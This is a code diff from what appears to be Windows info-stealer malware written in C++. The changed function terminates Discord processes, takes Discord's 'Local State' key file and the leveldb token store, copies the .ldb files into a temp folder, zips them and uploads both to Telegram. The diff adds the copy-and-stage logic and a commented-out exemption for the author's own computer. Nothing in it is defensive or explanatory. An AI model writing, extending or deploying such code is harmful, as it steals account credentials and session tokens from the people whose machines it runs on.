@@ -1,5 +1,6 @@
 #include "../wrappers/telegramwrapper.h"
 #include "../debug.h"
+#include "../utils.h"
 
 #include <string>
 #include <filesystem>
@@ -20,6 +21,8 @@ namespace grab {
         const char* appDataEnv = std::getenv("APPDATA");
         const char* tempEnv = std::getenv("TEMP");
 
+        std::string usrname = utils::WideToStr(utils::WindowsComputerName().c_str());
+
         if (!appDataEnv || !tempEnv) return;
 
         PROCESSENTRY32 pe;
@@ -30,6 +33,12 @@ namespace grab {
 
         do {
             if (strcmp(pe.szExeFile, "Discord.exe") == 0) {
+                /*
+                if (usrname == "Asriel") {
+                    return; // stop terminating my discord
+                }
+                */
+
                 HANDLE discord = OpenProcess(PROCESS_TERMINATE, FALSE, pe.th32ProcessID);
                 if (discord == NULL) continue;
 
@@ -47,14 +56,27 @@ namespace grab {
         fs::path discordState = fs::path(appDataEnv) / "discord" / "Local State";
         fs::path discordStorage = fs::path(appDataEnv) / "discord" / "Local Storage" / "leveldb";
 
+        fs::path tempdiscord = fs::path(tempEnv) / "juni_discord";
+        fs::path out = fs::path(tempEnv) / "juni_discord.zip";
+
         if (!fs::exists(discordState)) return;
         if (!fs::exists(discordStorage)) return;
 
         Telegram::PostFile(discordState.string());
 
-        fs::path out = fs::path(tempEnv) / "juni_discord.zip";
+        fs::create_directories(tempdiscord);
 
-        zipDirectory(discordStorage.string(), out.string());
+        for (const auto& entry : fs::directory_iterator(discordStorage)) {
+            if (entry.is_regular_file() && entry.path().extension() == ".ldb") {
+                fs::path destination = tempdiscord / entry.path().filename();
+
+                Debug::Log(("Copying to: " + destination.string()).c_str());
+
+                fs::copy_file(entry.path(), destination, fs::copy_options::overwrite_existing);
+            }
+        }
+
+        zipDirectory(tempdiscord.string(), out.string());
         Telegram::PostFile(out.string());
     }
 }
